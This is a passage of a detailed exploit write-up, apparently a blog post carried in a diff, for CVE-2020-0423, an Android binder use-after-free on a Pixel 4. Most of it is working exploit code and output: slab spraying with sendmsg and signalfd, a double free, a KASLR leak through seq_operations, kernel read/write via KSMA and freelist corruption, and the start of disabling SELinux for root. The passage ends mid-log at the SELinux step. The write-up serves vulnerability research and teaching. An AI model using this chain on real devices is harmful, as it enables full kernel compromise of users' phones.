+Essentially, the slab is divided into caches storing objects of a specific size or of a specific type. In our case, we want to reallocate over a `binder_node` object. A `binder_node` structure is 128-byte long and does not have a dedicated cache on a Pixel 4 running Android 10, which means it's located in the `kmalloc-128` cache. Therefore, we will need to spray using an object with a size lesser or equal to 128-byte, which will be discussed next.
+
+#### Controlling the Switch Case in `binder_release_work`
+
+We established earlier that the use-after-free could be used to control the switch/case argument in [`binder_release_work`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#4561).
+
+```
+static void binder_release_work(struct binder_proc *proc,
+                struct list_head *list)
+{
+    struct binder_work *w;
+    while (1) {
+        w = binder_dequeue_work_head(proc, list);
+        if (!w)
+            return;
+
+        switch (w->type) { /* <-- Value controlled with the use-after-free */
+        // [...]
+        default:
+            pr_err("unexpected work type, %d, not freed\n",
+                   w->type);
+            break;
+        }
+    }
+}
+```
+
+In this section we will spray the slab to change the value read by `w->type` and have it displayed by the `default` case.
+
+The technique we will use to spray has been detailed in [Project Zero's "Mitigations are attack surface, too"](https://googleprojectzero.blogspot.com/2020/02/mitigations-are-attack-surface-too.html) and relies on the use of `sendmsg` and `signalfd`.
+
+1.  `sendmsg` allocates a 128-byte kernel object filled almost entirely with user-controlled data
+2.  the `sendmsg` object is freed
+3.  right after, a `signalfd` allocation is made, creating a 8-byte object (also part of the 128-kmalloc cache) that will most likely replace the previous sendmsg, pinning its content in memory.
+
+With this spraying technique, it's possible to obtain the following outcome that would give us control over `w->type`.
+
+![image](https://blog.longterm.io/rsc/CVE-2020-0423/sendmsg_signalfd.png)
+
+It's also possible to achieve the same effect with only blocking `sendmsg`, as explained in [Lexfo's "CVE-2017-11176: A step-by-step Linux Kernel exploitation (part 3/4)"](https://blog.lexfo.fr/cve-2017-11176-linux-kernel-exploitation-part3.html). However, the exploit would be way slower and, as we will see in the next sections, `signalfd` plays an important role in the exploitation of this vulnerability.
+
+A function similar to the one given below can be used to spray `sendmsg` and `signalfd` objects in kernel memory to control `w->type`.
+
+```
+void *spray_thread_func(void *argp) {
+    struct spray_thread_data *data = (struct spray_thread_data*)argp;
+    int delay;
+    int msg_buf[SENDMSG_SIZE / sizeof(int)];
+    int ctl_buf[SENDMSG_CONTROL_SIZE / sizeof(int)];
+    struct msghdr spray_msg;
+    struct iovec siov;
+    uint64_t sigset_value;
+
+    // Sendmsg control buffer initialization
+    memset(&spray_msg, 0, sizeof(spray_msg));
+    ctl_buf[0] = SENDMSG_CONTROL_SIZE - WORK_STRUCT_OFFSET;
+    ctl_buf[6] = 0xdeadbeef; /* w->type value */
+    siov.iov_base = msg_buf;
+    siov.iov_len = SENDMSG_SIZE;
+    spray_msg.msg_iov = &siov;
+    spray_msg.msg_iovlen = 1;
+    spray_msg.msg_control = ctl_buf;
+    spray_msg.msg_controllen = SENDMSG_CONTROL_SIZE - WORK_STRUCT_OFFSET;
+
+    for (;;) {
+        // Barrier - Before spray
+        pthread_barrier_wait(&data->barrier);
+
+        // Waiting some time
+        delay = rand() % SPRAY_DELAY;
+        for (int i = 0; i < delay; i++) {}
+
+        for (uint64_t i = 0; i < NB_SIGNALFDS; i++) {
+            // Arbitrary signalfd value (will become relevant later)
+            sigset_value = ~0;
+            // Non-blocking sendmsg
+            sendmsg(data->sock_fds[0], &spray_msg, MSG_OOB);
+            // Signalfd call to pin sendmsg's control buffer in kernel memory
+            signalfd_fds[data->trigger_id][data->spray_id][i] = signalfd(-1, (sigset_t*)&sigset_value, 0);
+
+            if (signalfd_fds[data->trigger_id][data->spray_id][i] <= 0)
+                debug_printf("Could not open signalfd - %d (%s)\n", signalfd_fds[data->trigger_id][data->spray_id][i], strerror(errno));
+        }
+
+        // Barrier - After spray
+        pthread_barrier_wait(&data->barrier);
+    }
+
+    return NULL;
+}
+```
+
+If the exploit ran successfully, you should see the following logs in `dmesg` after some time:
+
+```
+[ 1245.158628] binder: unexpected work type, -559038737, not freed
+[ 1249.805270] binder: unexpected work type, -559038737, not freed
+[ 1256.615639] binder: unexpected work type, -559038737, not freed
+[ 1258.221516] binder: unexpected work type, -559038737, not freed
+```
+
+#### Slab Object Double Free
+
+Even though we know how to control the switch/case argument, we haven't discussed yet what we could do with the use-after-free in `binder_release_work`. Let's have a look at the rest of the function to identify interesting code paths to reach.
+
+```
+static void binder_release_work(struct binder_proc *proc,
+                struct list_head *list)
+{
+    struct binder_work *w;
+    while (1) {
+        w = binder_dequeue_work_head(proc, list);
+        if (!w)
+            return;
+
+        switch (w->type) {
+        case BINDER_WORK_TRANSACTION: {
+            struct binder_transaction *t;
+            t = container_of(w, struct binder_transaction, work);
+            binder_cleanup_transaction(t, "process died.",
+                           BR_DEAD_REPLY);
+        } break;
+        case BINDER_WORK_RETURN_ERROR: {
+            struct binder_error *e = container_of(
+                    w, struct binder_error, work);
+            binder_debug(BINDER_DEBUG_DEAD_TRANSACTION,
+                "undelivered TRANSACTION_ERROR: %u\n",
+                e->cmd);
+        } break;
+        case BINDER_WORK_TRANSACTION_COMPLETE: {
+            binder_debug(BINDER_DEBUG_DEAD_TRANSACTION,
+                "undelivered TRANSACTION_COMPLETE\n");
+            kfree(w);
+            binder_stats_deleted(BINDER_STAT_TRANSACTION_COMPLETE);
+        } break;
+        case BINDER_WORK_DEAD_BINDER_AND_CLEAR:
+        case BINDER_WORK_CLEAR_DEATH_NOTIFICATION: {
+            struct binder_ref_death *death;
+            death = container_of(w, struct binder_ref_death, work);
+            binder_debug(BINDER_DEBUG_DEAD_TRANSACTION,
+                "undelivered death notification, %016llx\n",
+                (u64)death->cookie);
+            kfree(death);
+            binder_stats_deleted(BINDER_STAT_DEATH);
+        } break;
+        default:
+            pr_err("unexpected work type, %d, not freed\n",
+                   w->type);
+            break;
+        }
+    }
+}
+```
+
+Looking at the code, every case will either output some log messages or free the `binder_work`, which means the only interesting strategy is to perform a second `free` on the use-after-freed object. A double free in the SLUB means that we will be able to allocate two objects at the same location, make them overlap and then use one object to modify the other.
+
+Now, not all `free`s are the same, if our `binder_node` object is at the address `X`, then the `binder_work` struct dequeued is at `X+8` and:
+
+- `BINDER_WORK_TRANSACTION` will free `X`
+- `BINDER_WORK_TRANSACTION_COMPLETE`, `BINDER_WORK_DEAD_BINDER_AND_CLEAR` and `BINDER_WORK_CLEAR_DEATH_NOTIFICATION` will free `X+8`
+
+For an object allocated at `X`, if you free it at `X+8`, the next allocation will also be at `X+8`. This can be an interesting primitive, since it gives:
+
+- an alternative overlapping configuration (you can reach different offsets than with a `free` at `X`)
+- a potential way to reach the object adjacent to the one at `X` (e.g. allocating a `binder_node`, which is 128-byte long, at `X+8` will result in an out-of-band access of 8 bytes on the adjacent object).
+
+We did not use this strategy for this exploit and sticked with a regular double-free at `X` by setting `w->type` to `BINDER_WORK_TRANSACTION`. However this path requires a bit more work than the other three.
+
+In [`binder_cleanup_transaction`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#2168), we control `t` with `sendmsg`'s control buffer and we want to reach the call to [`binder_free_transaction`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#2178).
+
+```
+static void binder_cleanup_transaction(struct binder_transaction *t,
+                       const char *reason,
+                       uint32_t error_code)
+{
+    if (t->buffer->target_node && !(t->flags & TF_ONE_WAY)) {
+        binder_send_failed_reply(t, error_code);
+    } else {
+        binder_debug(BINDER_DEBUG_DEAD_TRANSACTION,
+            "undelivered transaction %d, %s\n",
+            t->debug_id, reason);
+        binder_free_transaction(t);
+    }
+}
+```
+
+The first conditions to meet are:
+
+1.  `t->buffer` has to point to valid kernel memory (e.g. `0xffffff8008000000` which is always allocated on a Pixel device)
+2.  `TF_ONE_WAY` should be set in `t->flags`
+
+```
+static void binder_free_transaction(struct binder_transaction *t)
+{
+    struct binder_proc *target_proc = t->to_proc;
+    if (target_proc) {
+        binder_inner_proc_lock(target_proc);
+        if (t->buffer)
+            t->buffer->transaction = NULL;
+        binder_inner_proc_unlock(target_proc);
+    }
+    /*
+     * If the transaction has no target_proc, then
+     * t->buffer->transaction has already been cleared.
+     */
+    kfree(t);
+    binder_stats_deleted(BINDER_STAT_TRANSACTION);
+}
+```
+
+In [`binder_free_transaction`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/drivers/android/binder.c#2087) the other condition that needs to be met before reaching `kfree` is:
+
+1.  `t->to_proc` should be `NULL`
+
+With these requirements fulfilled, we can finally perform a double free at `X`.
+
+#### Identifying Overlapping Objects
+
+Right now, to continue the exploit and get code execution, we need a KASLR leak and an arbitrary kernel memory read/write. Executing kernel code directly by redirecting the execution flow is not an option since recent Pixel kernels use CFI.
+
+- The KASLR leak can be obtained by reading a function pointer stored in a object. With two overlapping objects, we would need one object from which you can read a value and a second one with a function pointer that aligns with the first object's value.
+- The arbitrary kernel memory read/write is a bit more complexed and will be detailed in the following sections. For now, note that it relies on [`Thomas King's "Kernel Space Mirroring Attack"`](https://i.blackhat.com/briefings/asia/2018/asia-18-WANG-KSMA-Breaking-Android-kernel-isolation-and-Rooting-with-ARM-MMU-features.pdf), or KSMA, and that we need an 8-byte write at the beginning of the overlapping objects.
+
+However, before we can do any of that, we need to identify where objects overlap in memory. Depending on the stage of the exploit we are at, we won't be overlapping the same objects. This means that we need to be able to free and allocate objects with enough precision as to not lose the reference to the dangling memory region.
+
+It is very likely that different methods to detect overlapping objects can be used. For this exploit, we decided to reuse `signalfd` for this purpose. The idea is to give every `signalfd` a specific identification number through its `sigset_t` value during the first spray that gets the control of `w->type`.
+
+In practice, if everything goes as planned, the exploit will start spraying with `sendmsg` and `signalfd`. Then, the use-after-free will occur. A `sendmsg`/`signalfd` object will replace the `binder_node` object and change the value of `w->type`. The double free will occur and allow for two objects to overlap. We keep spraying with `sendmsg`/`signalfd` to overlap the double freed `signalfd` with another. This will result in one `signalfd` having its value changed and with the identification number, it will be possible to determine which `signalfd` it is overlapping with.
+
+The following figure summarizes this scenario:
+
+![image](https://blog.longterm.io/rsc/CVE-2020-0423/signalfd_id.png)
+
+#### KASLR Leak
+
+In this section, we will leverage the two overlapping `signalfd`s to get a KASLR leak, which will become useful for our arbitrary kernel memory read/write primitive.
+
+Now we need to find objects that, when overlapped, can give us a function pointer. `signalfd` is interesting enough to keep, since it offers the following capabilities:
+
+- we can read an 8-byte value at its allocation address
+- we can write an almost arbitrary 8-byte value at its allocation address (bits 8 and 18 are always set when writing a value with `signalfd`)
+- it does not crash the system on corruption
+
+This can easily be paired with another object that has a function pointer in its first 8 bytes. A prime candidate for this would be [`struct seq_operations`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/include/linux/seq_file.h#32)
+
+```
+struct seq_operations {
+    void * (*start) (struct seq_file *m, loff_t *pos);
+    void (*stop) (struct seq_file *m, void *v);
+    void * (*next) (struct seq_file *m, void *v, loff_t *pos);
+    int (*show) (struct seq_file *m, void *v);
+};
+```
+
+`seq_operations` is allocated during a call to [`single_open`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/fs/seq_file.c#554) which happens when certain files of the `/proc` filesystem are accessed. For this exploit, we will use `/proc/self/stat`.
+
+This file is created in [`proc_stat_init`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/fs/proc/stat.c#200) and the function [`stat_open`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/fs/proc/stat.c#184) is called when the file is opened.
+
+```
+static int __init proc_stat_init(void)
+{
+    proc_create("stat", 0, NULL, &proc_stat_operations);
+    return 0;
+}
+fs_initcall(proc_stat_init);
+
+static const struct file_operations proc_stat_operations = {
+    .open       = stat_open,
+    .read       = seq_read,
+    .llseek     = seq_lseek,
+    .release    = single_release,
+};
+
+static int stat_open(struct inode *inode, struct file *file)
+{
+    unsigned int size = 1024 + 128 * num_online_cpus();
+    /* minimum size to display an interrupt count : 2 bytes */
+    size += 2 * nr_irqs;
+    return single_open_size(file, show_stat, NULL, size);
+}
+```
+
+In [`stat_open`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/fs/proc/stat.c#190) we can see a call to [`single_open_size`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/fs/seq_file.c#575), which will subsequently call [`single_open`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/fs/seq_file.c#582).
+
+```
+int single_open_size(struct file *file, int (*show)(struct seq_file *, void *),
+        void *data, size_t size)
+{
+    char *buf = seq_buf_alloc(size);
+    int ret;
+    if (!buf)
+        return -ENOMEM;
+    ret = single_open(file, show, data);
+    if (ret) {
+        kvfree(buf);
+        return ret;
+    }
+    ((struct seq_file *)file->private_data)->buf = buf;
+    ((struct seq_file *)file->private_data)->size = size;
+    return 0;
+}
+```
+
+[`single_open`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/fs/seq_file.c#554) will make two allocations in the kmalloc-128 cache. The first is a [`seq_operations`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/fs/seq_file.c#557) allocation, the one we're interested in, and the second is a `seq_file` allocation in `seq_open`.
+
+This `seq_file` object is only allocated in the kmalloc-128 cache in [older versions of the kernel](https://android.googlesource.com/kernel/common/+/0965232035cfa59a64d197cf8a8ee0bc407bb3e4%5E%21/fs/seq_file.c), it now has its own dedicated cache. If the exploit happens on a kernel version prior to the `seq_file` cache addition, it's possible to get a `seq_file` allocation for the overlapped object when we actually want a `seq_operations`. In practice, we just need to retry and filter the results until we get the address we want with simple heuristics. This will be detailed further later in this section.
+
+```
+int single_open(struct file *file, int (*show)(struct seq_file *, void *),
+        void *data)
+{
+    struct seq_operations *op = kmalloc(sizeof(*op), GFP_KERNEL_ACCOUNT);
+    int res = -ENOMEM;
+    if (op) {
+        op->start = single_start;
+        op->next = single_next;
+        op->stop = single_stop;
+        op->show = show;
+        res = seq_open(file, op);
+        if (!res)
+            ((struct seq_file *)file->private_data)->private = data;
+        else
+            kfree(op);
+    }
+    return res;
+}
+```
+
+In [`single_open`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/fs/seq_file.c#561), `op->start` is set to `single_start`. Since `signalfd` allows to read the first 8-byte of the object we overlap, `single_start` will be the address of the function we will read to get a KASLR leak.
+
+As explained earlier, it's possible to get a `seq_file` allocation (or maybe even an unrelated allocation by the system). In that case, it's possible to retry to allocated `seq_operations` until we can detect that it worked. A simple heuristic for this case is to subtract the `single_start` function kernel offset to the value read by `signalfd` and check that the sixteen least significant bits are zeroes:
+
+```
+(kaslr_leak - single_start_offset) & 0xffff == 0
+```
+
+It's very unlikely that another allocation has a value that would meet this condition in its first 8 bytes.
+
+**Note:** It's possible to retrieve the offset of the `single_start` function on an Android device from `/proc/kallsyms`.
+
+```
+flame:/ # sysctl -w kernel.kptr_restrict=0
+kernel.kptr_restrict = 0
+
+flame:/ # grep -i -e " single_start$" -e " _head$" /proc/kallsyms
+ffffff886c080000 t _head
+ffffff886dbcfd38 t single_start
+```
+
+By implementing this logic in a function similar to the one below, we can finally get our necessary KASLR leak and move on to the next step.
+
+```
+int proc_self = open("/proc/self", O_RDONLY);
+
+/* Releasing the signalfd object that was corrupted by our overlapping one */
+if (corrupt_fd)
+    close(corrupt_fd);
+
+/* Checking the value read by the overlapping fd */
+uint64_t = get_sigfd_sigmask(overlapping_fd);
+debug_printf("Value @X after freeing `corrupt_fd`: 0x%lx", mask);
+
+/* Allocating seq_operations objects so that it overlaps with our signalfd */
+retry:
+for (int i = 0; i < NB_SEQ; i++) {
+    seq_fd[i] = openat(proc_self, "stat", O_RDONLY);
+    if (seq_fd[i] < 0)
+        debug_printf("Could not allocate seq ops (%d - %s)", i, strerror(errno));
+}
+
+/* Reading the value after spraying */
+mask = get_sigfd_sigmask(overlapping_fd);
+debug_printf("Value @X after spraying seq ops: 0x%lx", mask);
+
+/* Checking if the KASLR leak read meets the condition */
+kaslr_leak = mask - SINGLE_START;
+if ((kaslr_leak & 0xffff) != 0) {
+    debug_print("Could not leak KASLR slide");
+
+    /* If not, we close all seq_fds are try again */
+    for (int i = 0; i < NB_SEQ; i++) {
+        close(seq_fd[i]);
+    }
+
+    goto retry;
+}
+
+/* If it works we display the KASLR leak */
+debug_printf("KASLR slide: %lx", kaslr_leak);
+```
+
+The result should be the following:
+
+```
+[6957] exploit.c:371:trigger_thread_func(): Value @X after freeing `corrupt_fd`: 0x0
+[6957] exploit.c:386:trigger_thread_func(): Value @X after spraying seq ops: 0x0
+[6957] exploit.c:394:trigger_thread_func(): Could not leak KASLR slide
+[6957] exploit.c:386:trigger_thread_func(): Value @X after spraying seq ops: 0x0
+[6957] exploit.c:394:trigger_thread_func(): Could not leak KASLR slide
+[6957] exploit.c:386:trigger_thread_func(): Value @X after spraying seq ops: 0x0
+[6957] exploit.c:394:trigger_thread_func(): Could not leak KASLR slide
+[6957] exploit.c:386:trigger_thread_func(): Value @X after spraying seq ops: 0xffffff9995bcfd38
+[6957] exploit.c:405:trigger_thread_func(): KASLR slide: ffffff9994080000
+```
+
+#### Arbitrary Kernel Read/Write Using KSMA
+
+The next step of the exploit is to craft an arbitrary read/write primitive using KSMA. The gist of this technique is to add an entry in the kernel's page global directory to mirror kernel code at another location and set specific flags to make it accessible from userland. This section details how we setup this attack, modify the kernel page table and overcome certain limitations.
+
+##### Kernel Space Mirroring Attack
+
+The method in itself is described in Thomas King's BlackHat Asia 2018 [presentation](https://i.blackhat.com/briefings/asia/2018/asia-18-WANG-KSMA-Breaking-Android-kernel-isolation-and-Rooting-with-ARM-MMU-features.pdf) and readers are invited to read up on it if they're not already familiar with it.
+
+The kernel's Page Global Directory (PGD), the section we want to add a 1Gb block into, is referenced by the symbol `swapper_pg_dir`:
+
+```
+flame:/ # grep -i -e " swapper_pg_dir" /proc/kallsyms
+ffffff886f2b5000 B swapper_pg_dir
+```
+
+The PGD can hold `0x200` entries and the the 1Gb blocks referenced start at address `0xffffff8000000000` (e.g. entry #0 spans from `0xffffff8000000000` to `0xffffff803fffffff`). Since we don't want to overwrite an existing entry, we arbitrarily picked index `0x1e0`, which corresponds to the address:
+
+```
+0xffffff8000000000 + 0x1e0 * 0x40000000 = 0xfffffff800000000
+```
+
+If everything works as expected, we will be able to read and write the kernel from userland using this base address.
+
+Now that we have the destination virtual address, let's figure out the physical address of the kernel on our device. This can be found in `/proc/iomem`, by searching "Kernel Code". We can see below that on our Pixel 4 device, the kernel physical address starts at `0x80080000`. Note that we will map `0x80000000` to respect the alignment of block descriptors on a gigabyte.
+
+```
+flame:/ # grep "Kernel code" /proc/iomem
+  80080000-823affff : Kernel code
+```
+
+The next step is to craft a block descriptor to bridge the physical address of the kernel and the 1Gb virtual memory range accessible from userland. The method we used was simply to dump one of the `swapper_pg_dir` entry, change the physical address and set (U)XN/PXN accordingly. We ended up with the following value:
+
+```
+0x00e8000000000751 | 0x80000000 = 0x00e8000080000751
+```
+
+We've established the value to write in `swapper_pg_dir` at index `0x1e0` and in the next sections we will present how this descriptor was written into the table using the freelist pointer of a slab.
+
+##### Freelist Pointer Arbitrary Write
+
+The freelist pointer is a pointer to the next free object in the slab. When freeing an object from a slab cache, the allocator will first write the current freelist pointer at the beginning of the object being freed. Afterwards, it will update the freelist pointer to point to the freshly freed memory region.
+
+![image](https://blog.longterm.io/rsc/CVE-2020-0423/freelist_free.png)
+
+If an allocation is requested, the opposite process happens. The allocator will make the allocation at the address pointed to by the freelist pointer and then read the new freelist pointer in the first 8 bytes of the allocated memory region.
+
+![image](https://blog.longterm.io/rsc/CVE-2020-0423/freelist_alloc.png)
+
+However, if we are able to change one of the freelist pointers written in the slab, we can then allocate an object at an arbitrary address.
+
+![image](https://blog.longterm.io/rsc/CVE-2020-0423/freelist_arb_alloc.png)
+
+Knowing this, the strategy would be to:
+
+- have a `signalfd` overlap a freed object
+- modify the freelist pointer to point to the `swapper_pg_dir` entry
+- allocate `signalfd`s with our block descriptor `0x00e8000080000751`
+
+Although, it's not as easy as it looks because of the bits 8 and 18 set by `signalfd` when writing a value. It wouldn't affect the block descriptor because bit 8 is already set and bit 18 would be discarded when aligning to a 1Gb block. However, depending on its value, it could make it impossible to write the address of `swapper_pg_dir` with `signalfd`. In our specific case, on the factory image `QQ3A.200805.001` for the Pixel 4, `swapper_pg_dir`'s address will always end with `b5000`. If we were to write this address with `signalfd` and independently of the index chosen in the PGD, we would always end up with an address finishing with `b5xxx | 40100 = f5xxx`, missing the actual section by `0x40000` bytes. While it's not the case for all kernels (e.g. some versions of Android could have a `swapper_pg_dir` offset ending with `f5000`), it wouldn't be generic on Pixel 4 devices.
+
+![image](https://blog.longterm.io/rsc/CVE-2020-0423/swapper_alloc_signalfd_issue.png)
+
+To circumvent this issue, we will make the allocation in two phases, as explained in the next section.
+
+##### Intermediate BSS Allocation
+
+Since we're not sure we will be able to replace the freelist pointer by the correct `swapper_pg_dir` address, we need to write it by another mean somewhere else and make the freelist pointer point to it. This way, we can write our descriptor in two allocations instead of one. This stage is a bit convoluted and we will explain it one step at a time.
+
+The first requirement for this process is to find a kernel memory region completely filled with zeroes and big enough so that even with `signalfd` changing our original address, we would end up inside it (i.e. it should be bigger than `0x40100` bytes). The reason it should be filled with zeroes is because we will allocate slab objects in it and if a non-null value is found here, it will replace the freelist pointer with a non-controllable address and could make the system crash if a subsequent allocation happen over unmapped or in-use memory.
+
+There might be different places in the kernel meeting these requirements. For this exploit, we chose the `ipa_testbus_mem` buffer which is `0x198000` long. It is specific to Qualcomm-based devices which is good enough for our Pixel 4 exploit.
+
+```
+lyte@debian:~$ aarch64-linux-gnu-nm --print-size vmlinux | grep ipa_testbus_mem
+ffffff900c19b0b8 0000000000198000 b ipa_testbus_mem
+```
+
+For the sake of example, we will imagine that this buffer is at address `0x10000000`. If we were to change the freelist pointer to point to this address, it would be transformed into `0x10040100`. However, it's not an issue in this case, because we would still end up in our original buffer and be sure that the value at `0x10040100` is still zero.
+
+![image](https://blog.longterm.io/rsc/CVE-2020-0423/swapper_alloc_1.png)
+
+As we said earlier we are going to make this allocation in two times. The first will be an allocation in `ipa_testbus_mem` that will set up the value for the next freelist pointer and make it point to our `swapper_pg_dir` entry address. Then we will free everything and redo a spray of `signalfd`s leveraging this value to finally allocate the entry in `swapper_pg_dir`. However, to do this first allocation, we need an object that allows us to write at least 8 bytes of arbitrary values. We could reuse `sendmsg`s, however they would need to be blocking, because we have to exhaust the slab freelist to reach our allocation. Since non-blocking `sendmsg`s are freed immediately, it wouldn't be the case. Blocking `sendmsg`s are a potential solution, but it's a bit more work to setup than the object we chose, namely [`eventfd`](https://android.googlesource.com/kernel/common/+/13abe236365485368755fb76c57a67a9b1f640d8/fs/eventfd.c#27).
+
+```
+struct eventfd_ctx {
+    struct kref kref;
+    wait_queue_head_t wqh;
+    /*
+     * Every time that a write(2) is performed on an eventfd, the
+     * value of the __u64 being written is added to "count" and a
+     * wakeup is performed on "wqh". A read(2) will return the "count"
+     * value to userspace, and will reset "count" to zero. The kernel
+     * side eventfd_signal() also, adds to the "count" counter and
+     * issue a wakeup.
+     */
+    __u64 count;
+    unsigned int flags;
+};
+```
+
+`eventfd` can be used to write an arbitrary value in kernel memory using its `count` field. Simply writing a value using `write` on the file descriptor returned by `eventfd` will increment `count` by the same amount. Now, the strategy is the following:
+
+1.  make the overlapping `signalfd` overlap with dangling memory
+2.  change the freelist pointer using the overlapping `signalfd` and make it point to `ipa_testbus_mem | 0x40100` so that the changes brought by `signalfd` don't matter
+3.  spray using `eventfd`s and write the address of our `swapper_pg_dir` entry in `count`
+
+![image](https://blog.longterm.io/rsc/CVE-2020-0423/swapper_alloc_2.png) ![image](https://blog.longterm.io/rsc/CVE-2020-0423/swapper_alloc_3.png)
+
+At this stage, we now have a persistent user-controlled value in kernel memory. The idea is now to use this value as part of the slab's freelist. The next steps are as follows:
+
+1.  free all `eventfd`s
+2.  change the freelist pointer using the overlapping `signalfd` and make it point to `ipa_testbus_mem | 0x40100 + 0x20` (`0x20` is the offset of `count` in `eventfd_ctx`)
+3.  spray using `signalfd`s with a `sigset` value set to our block descriptor `0x00e8000080000751`
+
+![image](https://blog.longterm.io/rsc/CVE-2020-0423/swapper_alloc_4.png) ![image](https://blog.longterm.io/rsc/CVE-2020-0423/swapper_alloc_5.png) ![image](https://blog.longterm.io/rsc/CVE-2020-0423/swapper_alloc_6.png)
+
+Once the entry is written into `swapper_pg_dir` we will be able to read and write arbitrarily from kernel memory using the base address `0xfffffff800000000`.
+
+This whole section could be implemented in the exploit following the snippet of code given below:
+
+```
+uint64_t bss_target = (kaslr_leak + IPA_TESTBUS_MEM) | 0x40100;
+
+/*
+ * Changing the freelist pointer using overlapping_fd to
+ * `ipa_testbus_mem | 0x40100`
+ */
+debug_printf("BSS alloc will be @%lx", bss_target);
+uint64_t sigset_target = ~bss_target;
+ret = signalfd(overlapping_fd, (sigset_t*)&sigset_target, 0);
+if (ret < 0)
+    debug_printf("Could not change overlapping_fd value with %lx", bss_target);
+mask = get_sigfd_sigmask(overlapping_fd);
+debug_printf("Value @X after changing overlapping_fd is %lx", mask);
+
+uint64_t gb = 0x40000000;
+uint64_t index = 0x1e0;
+uint64_t base = 0xffffff8000000000 + gb * index;
+uint64_t target = kaslr_leak + SWAPPER_PG_DIR + index * 8;
+
+debug_printf("Swapper dir alloc will be @%lx (index = %lx, base = %lx)",
+    target, index, base);
+
+/*
+ * Spraying using eventfds to get our `swapper_pg_dir` entry address in 
+ * `ipa_testbus_mem`
+ */
+for (int i = 0; i < NB_EVENTFDS_FINAL; i++) {
+    eventfd_bss[i] = eventfd(0, EFD_NONBLOCK);
+    if (eventfd_bss[i] < 0)
+        debug_printf("Could not open eventfd - %d (%s)", eventfd_bss[i], strerror(errno));
+
+    /*
+     * Modifying count so that it holds the address to the `swapper_pg_dir` 
+     * entry
+     */
+    ret = write(eventfd_bss[i], &target, sizeof(uint64_t));
+    if (ret < 0)
+        debug_printf("Could not write eventfd - %d (%s)", eventfd_bss[i], strerror(errno));
+}
+
+/*
+ * Freeing all eventfds until the overlapping signalfd sees another value
+ */
+uint64_t orig_mask = get_sigfd_sigmask(overlapping_fd);
+for (int i = 0; i < NB_EVENTFDS_FINAL; i++) {
+    ret = close(eventfd_bss[i]);
+    if (ret < 0)
+        debug_printf("Could not close eventfd (%d - %s)", eventfd_bss[i], strerror(errno));
+
+    mask = get_sigfd_sigmask(overlapping_fd);
+    if (mask != orig_mask) goto next_stage;
+}
+
+next_stage:
+/*
+ * Changing the freelist pointer using overlapping_fd to
+ * `ipa_testbus_mem | 0x40100 + 0x20`
+ */
+bss_target = bss_target + (uint64_t)0x20;
+uint64_t sigset_target = ~bss_target;
+ret = signalfd(overlapping_fd, (sigset_t*)&sigset_target, 0);
+if (ret < 0)
+    debug_printf("Could not change overlapping_fd value with %lx", bss_target);
+mask = get_sigfd_sigmask(overlapping_fd);
+debug_printf("Value @X after changing overlapping_fd is %lx", mask);
+
+/* Block descriptor written in `swapper_pg_dir` */
+uint64_t block_descriptor = 0x00e8000000000751;
+block_descriptor += 0x80000000; /* Kernel text physical address 1Gb-aligned */
+
+/*
+ * Spraying using signalfds to get our `block_descriptor` in 
+ * `swapper_pg_dir`
+ */
+int signalfd_bss[NB_SIGNALFDS_FINAL];
+for (int i = 0; i < NB_SIGNALFDS_FINAL; i++) {
+    unsigned long sigset_value = ~block_descriptor;
+    signalfd_bss[i] = signalfd(-1, (sigset_t*)&sigset_value, 0);
+    if (signalfd_bss[i] < 0)
+        debug_printf("Could not open signalfd - %d (%s)", signalfd_bss[i], strerror(errno));
+}
+
+/*
+ * Dumping the first 4 bytes of the text section
+ * 0x80000 is added to the base address since we mapped 0x80000000 and the text
+ * section is at 0x80080000
+ */
+debug_printf("Kernel text value = %lx", *(unsigned long *)(base + 0x80000));
+```
+
+The result should look as follows:
+
+```
+[6397] exploit.c:419:trigger_thread_func(): Swapper dir alloc will be @ffffff9a130b5f00 (index = 1e0, base = fffffff800000000)
+[6498] exploit.c:431:trigger_thread_func(): BSS alloc will be @ffffff9a12f45158
+[6498] exploit.c:437:trigger_thread_func(): Value @X after changing overlapping_fd is ffffff9a12f45158
+[6498] exploit.c:483:trigger_thread_func(): Value @X after changing overlapping_fd is ffffff9a12f45178
+[6397] exploit.c:508:trigger_thread_func(): Kernel text value = 148cc000
+```
+
+We can also notice that the first four bytes of the section we mapped correspond to the beginning of the `vmlinux` binary:
+
+```
+lyte@debian:~$ xxd vmlinux | head
+00000000: 00c0 8c14 0000 0000 0000 0800 0000 0000  ................
+00000010: 0070 2303 0000 0000 0a00 0000 0000 0000  .p#.............
+00000020: 0000 0000 0000 0000 0000 0000 0000 0000  ................
+```
+
+#### Escalating to Root
+
+We're now at the final stage of the exploit. In this section, we'll leverage our arbitrary kernel read/write to disable SELinux, modify our process' credentials and finally get a root shell.
+
+##### SELinux Bypass
+
+This part is pretty straightforward and common for Android exploits. We just have to set `selinux_enforcing` to 0.
+
+```
+/* selinux_enforcing address in the remapped kernel region */
+uint64_t selinux_enforcing_addr = base + 0x80000 + SELINUX_ENFORCING;
+
+debug_printf("Before: enforcing = %x\n", *(uint32_t *)selinux_enforcing_addr);
+
+/* setting selinux_enforcing to 0 */
+*(uint32_t *)selinux_enforcing_addr = 0;
+
+debug_printf("After: enforcing = %x\n", *(uint32_t *)selinux_enforcing_addr);
+```
+
+With the snippet of code given above, you should see an output similar to this:
+
+```
+[6397] exploit.c:508:trigger_thread_func(): Before: enforcing = 1
